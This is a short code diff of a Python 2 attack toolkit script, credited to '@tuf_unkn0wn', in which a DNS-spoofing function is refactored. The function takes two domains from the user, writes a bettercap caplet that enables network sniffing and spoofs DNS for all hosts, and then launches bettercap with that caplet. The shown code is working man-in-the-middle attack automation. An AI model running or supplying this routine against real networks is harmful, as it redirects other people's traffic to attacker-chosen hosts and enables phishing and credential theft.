@@ -1,4 +1,4 @@
-#!/usr/local/bin/python
+#!/usr/bin/env python2
 # coding: latin-1
 #if you use this code give me credit @tuf_unkn0wn
 #i do not give you permission to show / edit this script without my credit
@@ -40,10 +40,11 @@ banner3list = [red, blue, green, purple]
 def dnsspoofall():
 	domain1 = raw_input("\033[1mDomain1:\033[0m ")
 	domain2 = raw_input("\033[1mDomain2:\033[0m ")
-	os.system('echo "net.sniff on\n" >> dnsall.cap')
-	os.system('echo "set dns.spoof.domains {0},{1}\n" >> dnsall.cap'.format(domain1,domain2))
-	os.system('echo "set dns.spoof.all true\n" >> dnsall.cap')
-	os.system('echo "dns.spoof on\n" >> dnsall.cap')
+	with open('dnsall.cap', 'w') as f:
+		f.write('net.sniff on\n')
+		f.write('set dns.spoof.domains {0},{1}\n'.format(domain1,domain2))
+		f.write('set dns.spoof.all true\n')
+		f.write('dns.spoof on\n')
 	print '\n\033[93mto stop type "exit"\033[0m'
 	os.system("sleep 2")
 	os.system("bettercap -no-history -caplet dnsall.cap")
